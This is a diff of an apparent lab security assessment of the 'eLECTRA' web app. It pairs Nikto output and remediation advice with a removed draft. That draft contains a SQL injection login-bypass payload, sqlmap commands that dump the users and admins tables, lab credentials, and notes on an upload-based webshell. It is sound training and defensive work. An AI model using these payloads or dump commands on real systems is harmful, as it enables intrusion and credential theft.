@@ -1,6 +1,4 @@
-```bash
-
-- Nikto v2.6.1
+<HTML><HEAD></HEAD><BODY><!--StartFragment --><div><div></div><div><div><div><div><div><div><h1><span>eLECTRA Web Application Security Assessment</span></h1><h2><span>1. Initial Reconnaissance</span></h2><h3><span>Nikto Scan</span></h3><p><span>Nikto was used to scan the eLECTRA web application at </span><code><span>192.168.77.80</span></code><span> to identify potential security weaknesses, exposed resources, server configuration issues, and missing security headers.</span></p><p><span>The scan completed with 8,112 requests, zero errors, and 20 reported findings.</span></p><pre><code><span>- Nikto v2.6.1
 ---------------------------------------------------------------------------
 + Target IP:          192.168.77.80
 + Target Hostname:    192.168.77.80
@@ -9,164 +7,48 @@
 + Start Time:         2026-11-09 20:37:18 (GMT-5)
 ---------------------------------------------------------------------------
 + Server: Apache/2.4.67 (Debian)
-+ [000029] /: Cookie electra_session created without the httponly flag. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Cookies
-+ [999997] /robots.txt: Entry '/install-notes.txt' is returned a non-forbidden or redirect HTTP code (200). See: https://portswigger.net/kb/issues/00600600_robots-txt-file
++ [000029] /: Cookie electra_session created without the httponly flag.
++ [999997] /robots.txt: Entry '/install-notes.txt' is returned a non-forbidden or redirect HTTP code (200).
 + [750500] /uploads/: Directory indexing found. See: CWE-548
-+ [999997] /robots.txt: Entry '/uploads/' is returned a non-forbidden or redirect HTTP code (200). See: https://portswigger.net/kb/issues/00600600_robots-txt-file
-+ [999996] /robots.txt: contains 3 entries which should be manually viewed. See: https://developer.mozilla.org/en-US/docs/Glossary/Robots.txt
-+ No CGI Directories found (use '-C all' to force check all possible dirs). CGI tests skipped.
-+ [999990] OPTIONS: Allowed HTTP Methods: GET, HEAD .
++ [999997] /robots.txt: Entry '/uploads/' is returned a non-forbidden or redirect HTTP code (200).
++ [999996] /robots.txt: contains 3 entries which should be manually viewed.
++ No CGI Directories found.
++ [999990] OPTIONS: Allowed HTTP Methods: GET, HEAD.
 + [600050] Apache/2.4.67 appears to be outdated (current is at least 2.4.68).
-+ [999979] /images: RFC-1918 IP address found in the 'location' header. The IP is "10.0.2.100". See: https://portswigger.net/kb/issues/00600300_private-ip-addresses-disclosed
-+ [999988] /images: The web server may reveal its internal or real IP in the Location header via a request to with HTTP/1.0. The value is "10.0.2.100". See: https://nvd.nist.gov/vuln/detail/CVE-2000-0649
-+ [013587] /: Suggested security header missing: content-security-policy. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/CSP
-+ [013587] /: Suggested security header missing: permissions-policy. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Permissions-Policy
-+ [013587] /: Suggested security header missing: referrer-policy. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Referrer-Policy
-+ [013587] /: Suggested security header missing: strict-transport-security. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Strict-Transport-Security
-+ [013587] /: Suggested security header missing: x-content-type-options. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/X-Content-Type-Options
++ [999979] /images: RFC-1918 IP address found in the 'location' header. The IP is "10.0.2.100".
++ [999988] /images: The web server may reveal its internal or real IP in the Location header.
++ [013587] /: Suggested security header missing: content-security-policy.
++ [013587] /: Suggested security header missing: permissions-policy.
++ [013587] /: Suggested security header missing: referrer-policy.
++ [013587] /: Suggested security header missing: strict-transport-security.
++ [013587] /: Suggested security header missing: x-content-type-options.
 + [000301] /web.config: ASP config file is accessible.
 + [750500] /css/: Directory indexing found. See: CWE-548
 + [001631] /css/: This might be interesting.
 + [750500] /images/: Directory indexing found. See: CWE-548
-^[[B^[[B^[[B^[[B^[[B^[[B+ [007342] /: X-Frame-Options header is deprecated and was replaced with the Content-Security-Policy HTTP header with the frame-ancestors directive. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/X-Frame-Options
-+ [007352] /: The X-Content-Type-Options header is not set. This could allow the user agent to render the content of the site in a different fashion to the MIME type. See: https://www.netsparker.com/web-vulnerability-scanner/vulnerabilities/missing-content-type-header/
++ [007342] /: X-Frame-Options header is deprecated and was replaced with the Content-Security-Policy HTTP header with the frame-ancestors directive.
++ [007352] /: The X-Content-Type-Options header is not set.
 + 8112 requests: 0 errors and 20 items reported on the remote host
-+ End Time:           2026-11-09 20:51:28 (GMT-5) (850 seconds)
-
-```
-
-<img width="1663" height="867" alt="image" src="https://github.com/user-attachments/assets/e4e51f6b-9b48-4424-8dfd-94286e878e55" />
-Screenshot showing BurpSuite intercepting the http request to lab target at http://192.168.77.80.
-
-Part 2:
-
-<html>
-<body>
-<!--StartFragment--><b style="font-weight:normal;" id="docs-internal-guid-9ff7f8d2-7fff-eb50-8400-7aee247cd8a0"><div dir="ltr" style="margin-left:-66pt;" align="left">
-  |   |   |   |  
++ End Time:           2026-11-09 20:51:28 (GMT-5) (850 seconds)</span></code></pre><h3><span>Key Findings</span></h3><p><span>The scan identified several security concerns:</span></p><ul><li><p><strong><span>Directory indexing:</span></strong><span> The </span><code><span>/uploads/</span></code><span>, </span><code><span>/css/</span></code><span>, and </span><code><span>/images/</span></code><span> directories allow visitors to view their contents.</span></p></li><li><p><strong><span>Sensitive information exposure:</span></strong><span> </span><code><span>/install-notes.txt</span></code><span> is publicly accessible and contains internal application information.</span></p></li><li><p><strong><span>Session cookie security:</span></strong><span> The </span><code><span>electra_session</span></code><span> cookie is created without the </span><code><span>HttpOnly</span></code><span> flag.</span></p></li><li><p><strong><span>Internal IP disclosure:</span></strong><span> The </span><code><span>/images</span></code><span> response reveals the private IP address </span><code><span>10.0.2.100</span></code><span> in its Location header.</span></p></li><li><p><strong><span>Missing security headers:</span></strong><span> The application lacks several recommended headers, including Content-Security-Policy, Permissions-Policy, Referrer-Policy, Strict-Transport-Security, and X-Content-Type-Options.</span></p></li><li><p><strong><span>Exposed configuration:</span></strong><span> The </span><code><span>/web.config</span></code><span> file is accessible.</span></p></li><li><p><strong><span>Server version:</span></strong><span> The server identifies itself as Apache/2.4.67 on Debian.</span></p></li></ul><p><span>These findings indicate weaknesses in the application's information disclosure controls, server configuration, and browser-side security protections.</span></p><h3><span>Burp Suite Interception</span></h3><p><span>The following screenshot shows Burp Suite intercepting an HTTP request to the eLECTRA lab application at </span><code><span>http://192.168.77.80</span></code><span>. Burp Suite was used to inspect application requests and identify parameters that could be tested during later exercises.</span></p><p><span>&lt;img width="1663" height="867" alt="image" src="[</span><a href="https://github.com/user-attachments/assets/e4e51f6b-9b48-4424-8dfd-94286e878e55](https://github.com/user-attachments/assets/e4e51f6b-9b48-4424-8dfd-94286e878e55)"><span>https://github.com/user-attachments/assets/e4e51f6b-9b48-4424-8dfd-94286e878e55](https://github.com/user-attachments/assets/e4e51f6b-9b48-4424-8dfd-94286e878e55)</span></a><span>" /&gt;</span></p><div><hr></div><h2><span>2. Application Endpoint Mapping</span></h2><p><span>The application's accessible endpoints were mapped by navigating through the customer and administrator interfaces and inspecting their requests.</span></p>
+Endpoint | Method | Access | Location in Application | Interesting Inputs
 -- | -- | -- | -- | --
-Endpoint | Method | Who | Where in UI | Interesting input
-/login | GET | anyone | login, customer login | Email Address, Password
-/regiester | GET | anyone | New connection, Register | Name, Email address, Connection ID, Address, Password, Confirm Password.
-/lookup | GET | anyone | Bill lookup | Connection ID
-/quick/check | GET | anyone | Quick check | Connection ID
-/admin/login | GET | anyone | Staff login, staff | Email Address, Password
-/home | GET | customer | My dashboard | n/a
-/home/pay | GET | customer | My dashboard > Pay now | n/a
-/home/pdf | POST | customer | My dashboard > Download | n/a
-/home/profile | GET | customer | My account | Full Name, Email Address, Billing Address, New password.
-/home/upload | GET | customer | Upload Documents | Document Upload, Photo Upload.
-/admin | GET | admin | Admin dashboard | Add New Bill:Customer ID, Initial reading, Final reading, Month (Fixed options [January-December]), Year (Fixed options [2015-2029]).Update Rate:New rate
-/admin/customers | GET | admin | Customers | Name, email, address
-/admin/tools,/admin/tools/ping | GET | admin | Diagnostics | IP address
-/admin/login, | POST | anyone | Staff | Email Address, Password
-/admin/logout | POST | admin | Staff Logout | n/a
-/password/reset | GET | anyone | Login > “forgot your password?” | Email Address
-/password/email | POST | anyone(need accepted email) | Send Password Reset Link | Using the provided m.halloway account will provide a Swift_transportException error.
+/login | GET | Anyone | Customer login | Email address, password
+/regiester | GET | Anyone | New connection / Register | Name, email, connection ID, address, password, confirm password
+/lookup | GET | Anyone | Bill lookup | Connection ID
+/quick/check | GET | Anyone | Quick check | Connection ID
+/admin/login | GET | Anyone | Staff login | Email address, password
+/admin/login | POST | Anyone | Staff login submission | Email address, password
+/home | GET | Customer | Customer dashboard | None
+/home/pay | GET | Customer | Dashboard / Pay Now | None
+/home/pdf | POST | Customer | Dashboard / Download | Form data
+/home/profile | GET | Customer | My Account | Full name, email, billing address, new password
+/home/upload | GET | Customer | Upload Documents | Document upload, photo upload
+/admin | GET | Administrator | Admin dashboard | Customer ID, meter readings, month, year, new rate
+/admin/customers | GET | Administrator | Customers | Name, email, address
+/admin/tools | GET | Administrator | Diagnostics | IP address
+/admin/tools/ping | GET | Administrator | Diagnostics / Ping | IP address
+/admin/logout | POST | Administrator | Staff logout | None
+/password/reset | GET | Anyone | Login / Forgot Password | Email address
+/password/email | POST | Anyone | Password reset submission | Email address
 
-</div><br /></b><!--EndFragment-->
-</body>
-</html>
-
-<img width="1623" height="904" alt="image" src="https://github.com/user-attachments/assets/2221105d-7c49-437f-823b-654eb1f9c07c" />
-Screenshot showing `/install-notes.txt` a document with information for logging into the billing operations manager, support suppervisor, and database. 
-
-Both the billing operations manager and support supervisor are able to be logged into using admin login with the credentials found in `/install-notes.txt` 
-
-`billing operations manager : a.deshmukh@electra.lab / admin123 `
-`support supervisor : v.malone@electra.lab / trustno1 `
-
-This leaves the database account for later testing. It is possible that similar to the two admin/login accounts with their credentials still the same, the database account will likely remain with the same credentials as well. 
-
-It is also important to note that once signed into an admin account, using the staff login button does not work, and it seems that functionally it is not possible to log out of an account. 
-
-<img width="1169" height="484" alt="image" src="https://github.com/user-attachments/assets/c3ea3163-c8fb-4e6d-a05c-fa7429a67903" />
-
-Screenshot showing `robots.txt` a file that is for telling web scrappers and automated search engines to ignore the `/uploads/`, `/backup/`, and `/install-notes.txt` webpages. 
-
-
-<img width="1858" height="1114" alt="image" src="https://github.com/user-attachments/assets/783f15f1-81fe-4a05-b31d-bbeabca3a9e1" />
-
-Screenshot showing the Swift_TransportException (530) webpage that appears from `/password/reset` at `/password/email` once an accepted email is entered into the password reset. 
-
-Step 4
-
-<img width="1691" height="961" alt="image" src="https://github.com/user-attachments/assets/b01378c2-6d8a-4150-9b2f-7f85a699f2f5" />
-
-Screenshot showing the alert popup "test" when using reflected XSS in the URL.
-
-<img width="1609" height="1116" alt="image" src="https://github.com/user-attachments/assets/81b81d66-2bdb-4322-b301-cd0fbf9e7538" />
-This screenshot shows the unescaped input in the html.
-
-Step 5:
-<img width="1773" height="839" alt="image" src="https://github.com/user-attachments/assets/141d0ce5-57d0-4e0b-8286-bed025a2860a" />
-Screenshot showing the SQL ' OR '1'='1'# input into the email field with a random password entered
-
-``` bash
-
-' OR '1'='1'#
-
-```
-
-<img width="1867" height="607" alt="image" src="https://github.com/user-attachments/assets/f9602707-eb0f-4af4-86a7-ee659997d3b8" />
-
-Screenshot showing the login to Marcus Holloway after using the command 
-
-<img width="1837" height="644" alt="image" src="https://github.com/user-attachments/assets/1242dca0-a885-4fc4-ac3b-716dae841a94" />
-Screenshot showing the login to Anita Deshmukh after using the command. 
-
-
-Step 6 - 16
-<img width="1382" height="852" alt="image" src="https://github.com/user-attachments/assets/023ae999-b874-438b-8646-6b237741ba67" />
-
-Photo showing the .htaccess file being successfully uploaded
-
-<img width="1421" height="833" alt="image" src="https://github.com/user-attachments/assets/bf67bb18-8753-49d3-bc0a-674f1871eac8" />
-screenshot showing the note.txt file being successfully uploaded.
-
-
-<img width="1263" height="441" alt="image" src="https://github.com/user-attachments/assets/1c71ce4c-8eab-4b05-a267-d3e842ced396" />
-Screenshot showing the output of the `/note.txt?cmd=id` url being accessed along with the expected results. of `Uid=33(www-data) gid=33(www-data) groups=33(ww-data)`
-
-
-
-
-step 7 - 10 
-<img width="1867" height="1130" alt="image" src="https://github.com/user-attachments/assets/71b45c10-4418-4d89-8296-d528a770ef5e" />
-
-Screenshot with SQLmap showing the detection of possible routes for injection.
-
-`sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch --dbms=mysql`
-
-
-<img width="1887" height="1114" alt="image" src="https://github.com/user-attachments/assets/c30c9805-c039-4246-9de9-565123a19514" />
-
-Screenshot showing the enumeration for which database to target
-
-'sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch --dbs`
-
-<img width="1865" height="1060" alt="image" src="https://github.com/user-attachments/assets/79ea8733-c414-44e9-8a17-63acbad24b33" />
-
-Screenshot with table showing command, showing 'password_resets', 'users', 'admins', and 'bills'
-
-sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch -D electra --tables
-
-<img width="1494" height="1113" alt="image" src="https://github.com/user-attachments/assets/33234c36-cd51-4ef9-b3d9-25d562024a88" />
-`sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch -D electra -T users --columns`
-
-<img width="1734" height="1022" alt="image" src="https://github.com/user-attachments/assets/38cd03e9-33cd-4e55-a6c5-eea7a76943a5" />
-`sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch \
-   -D electra -T users -C name,email,password --dump`
-
-<img width="1921" height="1078" alt="image" src="https://github.com/user-attachments/assets/29de308a-88f7-4d7c-94c3-195a2d8a22f7" />
-`sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch \
-   -D electra -T admins --dump`
-
-Step 8 -13
-<img width="1189" height="439" alt="image" src="https://github.com/user-attachments/assets/1461639b-8c6c-4a14-af42-dbc30a0f8a79" />
-Screenshot showing that `.php` files are not allowed for upload. 
-
-<img width="1394" height="654" alt="image" src="https://github.com/user-attachments/assets/aca93e32-a5af-4131-ba61-ef966bc64bcf" />
-Screenshot showing the `.phtml` file being allowed to execute. This produces the following results when executed: `Uid=33(www-data) gid=33(www-data) groups=33(ww-data)`
-
-
+<h3><span>Recommended Security Improvements</span></h3><ol start="1"><li><p><strong><span>Secure database queries:</span></strong><span> Use prepared statements and parameterized queries throughout the application.</span></p></li><li><p><strong><span>Improve authentication:</span></strong><span> Enforce secure password handling, proper session management, and server-side authorization checks.</span></p></li><li><p><strong><span>Protect sensitive files:</span></strong><span> Remove installation notes, configuration files, and other internal resources from publicly accessible directories.</span></p></li><li><p><strong><span>Prevent XSS:</span></strong><span> Apply context-aware output encoding and validate user input.</span></p></li><li><p><strong><span>Secure file uploads:</span></strong><span> Use strict allow-lists, verify actual file contents, and generate safe filenames.</span></p></li><li><p><strong><span>Disable script execution in uploads:</span></strong><span> Store user-uploaded content outside the web root or configure the directory so uploaded files cannot execute.</span></p></li><li><p><strong><span>Restrict Apache configuration overrides:</span></strong><span> Disable </span><code><span>AllowOverride</span></code><span> for upload directories and prevent users from uploading server configuration files.</span></p></li><li><p><strong><span>Improve HTTP security:</span></strong><span> Configure appropriate security headers and secure session cookies.</span></p></li><li><p><strong><span>Limit database privileges:</span></strong><span> Ensure application database accounts have only the permissions required for their functions.</span></p></li><li><p><strong><span>Improve error handling:</span></strong><span> Prevent internal database and application errors from being displayed to ordinary users.</span></p></li></ol><h3><span>Conclusion</span></h3><p><span>The eLECTRA assessment demonstrated how multiple weaknesses can expose an application to serious security risks. Publicly accessible installation notes revealed internal information, SQL injection allowed authentication bypass and database enumeration, and inadequate upload validation allowed files with alternative extensions and uploaded configuration files to affect server behavior.</span></p><p><span>The most significant findings involved the application's lack of separation between user-controlled input and trusted application functionality. Database queries accepted manipulated input, and uploaded files were stored in a location where Apache could interpret them as executable content.</span></p><p><span>These findings demonstrate the importance of secure input handling, proper access controls, strict file validation, and server configurations that treat uploaded content as untrusted data.</span></p></div></div></div></div></div></div></div><div></div><!--EndFragment --></BODY></HTML>
